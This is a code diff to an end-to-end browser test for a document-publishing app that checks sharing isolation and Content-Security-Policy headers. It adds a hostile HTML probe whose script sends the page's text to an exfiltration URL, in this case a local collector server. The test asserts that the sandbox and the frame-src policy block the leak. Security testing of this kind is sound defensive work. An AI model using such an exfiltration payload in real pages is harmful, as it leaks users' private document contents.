@@ -1,8 +1,10 @@
 import { execFileSync } from "node:child_process";
+import { once } from "node:events";
+import { createServer } from "node:http";
 import { test } from "../harness.mjs";
 
 // Use the same publisher and renderer as the agent, with this run's local database and blobs.
-function publish(t, actor) {
+function publish(t, actor, exfilUrl) {
   const html = `<!doctype html><html lang="en"><head><style>
     body{margin:0;background:#f6f7f9;color:#182033;font:16px system-ui}
     main{max-width:940px;margin:8vh auto;padding:0 28px}h1{font-size:34px;letter-spacing:-1px;margin:0 0 8px}
@@ -24,11 +26,12 @@ function publish(t, actor) {
     };
     </script></body></html>`;
   const markdown = "# Delivery plan\n\n```mermaid\nflowchart LR\n  Review --> Launch\n```\n\n```js\nconst ready = true;\n```";
+  const hostileHtml = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Probe</title></head><body><p>TOP_SECRET_MARKER</p><script>window.location.href = ${JSON.stringify(exfilUrl)} + "?d=" + encodeURIComponent(document.body.innerText);</script></body></html>`;
   const { DATABASE_URL, WAKA_LOCAL_BLOB_DIR } = t.stack.env;
   return JSON.parse(execFileSync(process.execPath, ["--import", "tsx", "-e", `
     const { db, publishDoc, LocalDirBlobStore, sha256Hex } = require("@waka/db");
     const { renderDocMarkdown } = require("./lib/docs-renderer/render");
-    const { actor, html, markdown } = JSON.parse(require("node:fs").readFileSync(0, "utf8"));
+    const { actor, html, markdown, hostileHtml } = JSON.parse(require("node:fs").readFileSync(0, "utf8"));
     const blobs = new LocalDirBlobStore(process.env.WAKA_LOCAL_BLOB_DIR);
     (async () => {
       const source = Buffer.from(html), bytes = Buffer.from("client,stage\\nA,Review");
@@ -36,19 +39,29 @@ function publish(t, actor) {
       const createId = crypto.randomUUID(), title = "Project notes";
       const rendered = await renderDocMarkdown({ title, markdown, docId: createId, attachments: [{ name: "plan.csv", size: bytes.length, sha256: sha256Hex(bytes) }] });
       await publishDoc({ actor, blobs, title, createId, bytes: rendered.bytes, source: Buffer.from(markdown), assets: [], attachments: [{ path: "attachments/plan.csv", bytes }] });
-      console.log(JSON.stringify([first.doc.id, createId]));
+      const probeSource = Buffer.from(hostileHtml);
+      const probe = await publishDoc({ actor, blobs, title: "Navigation probe", source: probeSource, bytes: probeSource, assets: [], visibility: "specific", sourceFormat: "html" });
+      console.log(JSON.stringify([first.doc.id, createId, probe.doc.id]));
     })().finally(() => db.$client.end());
   `], {
     cwd: new URL("../../../apps/web/", import.meta.url), env: { PATH: process.env.PATH, DATABASE_URL, WAKA_LOCAL_BLOB_DIR },
-    input: JSON.stringify({ actor, html, markdown }), encoding: "utf8",
+    input: JSON.stringify({ actor, html, markdown, hostileHtml }), encoding: "utf8",
   }));
 }
 
 test("specific Docs isolate interactive filters, sharing and Markdown downloads", async t => {
+  const leaks = [];
+  const collector = createServer((req, res) => {
+    leaks.push(req.url ?? "/");
+    res.writeHead(200, { "content-type": "text/plain" }).end("ok");
+  }).listen(0, "127.0.0.1");
+  await once(collector, "listening");
+  try {
+  const exfilUrl = `http://127.0.0.1:${collector.address().port}/leak`;
   const owner = await t.user("Sam"), team = await t.team(owner, "Client Services");
   const peer = await t.member(owner, team, "Alex Chen");
   await t.member(owner, team, "Taylor Lee");
-  const [id, notes] = publish(t, { organizationId: team.id, userId: owner.userId });
+  const [id, notes, probeId] = publish(t, { organizationId: team.id, userId: owner.userId }, exfilUrl);
   const page = await t.page(owner, { viewport: { width: 1360, height: 900 } });
   await page.goto("/p/" + id);
   await page.getByText("Specific people", { exact: true }).waitFor({ timeout: 60000 });
@@ -100,7 +113,7 @@ test("specific Docs isolate interactive filters, sharing and Markdown downloads"
   await page.getByRole("option", { name: "Specific people" }).click();
   await notesLink.waitFor({ state: "hidden" });
   await page.getByRole("link", { name: /Executive overview/ }).waitFor();
-  await page.getByRole("button", { name: "Share", exact: true }).click();
+  await page.locator("article").filter({ hasText: "Executive overview" }).getByRole("button", { name: "Share", exact: true }).click();
   await alex.waitFor();
   await dialog.getByRole("radio", { name: "Public link" }).check();
   t.assert.equal(await access(), 404);
@@ -113,5 +126,27 @@ test("specific Docs isolate interactive filters, sharing and Markdown downloads"
   await dialog.getByRole("button", { name: "Confirm disable" }).click();
   await dialog.getByRole("button", { name: "Done" }).click();
   t.assert.equal(await access(), 404);
-  t.assert.deepEqual(page.errors, []);
+  // Verify frame-src 'self' blocks self-navigating HTML Docs both on client-side navigation from /pages and direct /p/:id loads.
+  const pagesRes = await page.request.get(t.base + "/pages");
+  t.assert.equal(pagesRes.headers()["content-security-policy"], "frame-src 'self'");
+  const readerRes = await page.request.get(t.base + "/p/" + probeId);
+  t.assert.equal(readerRes.headers()["content-security-policy"], "frame-src 'self'");
+  const rawRes = await page.request.get(t.base + "/p/" + probeId + "/raw?frame=1");
+  t.assert.match(rawRes.headers()["content-security-policy"] ?? "", /^sandbox allow-downloads allow-scripts/);
+  t.assert.doesNotMatch(rawRes.headers()["content-security-policy"] ?? "", /frame-src 'self'/);
+  await page.getByRole("link", { name: /Navigation probe/ }).click();
+  await page.waitForURL("**/p/" + probeId);
+  await page.locator("iframe").waitFor();
+  await page.waitForTimeout(800);
+  t.assert.deepEqual(leaks, []);
+  await page.goto("/p/" + probeId);
+  await page.locator("iframe").waitFor();
+  await page.waitForTimeout(800);
+  t.assert.deepEqual(leaks, []);
+  const unexpectedErrors = page.errors.filter(msg => !msg.includes("frame-src") && !msg.includes("Permissions policy violation"));
+  t.assert.deepEqual(unexpectedErrors, []);
+  t.assert.deepEqual(leaks, []);
+  } finally {
+    collector.close();
+  }
 }, { timeout: 150000 });
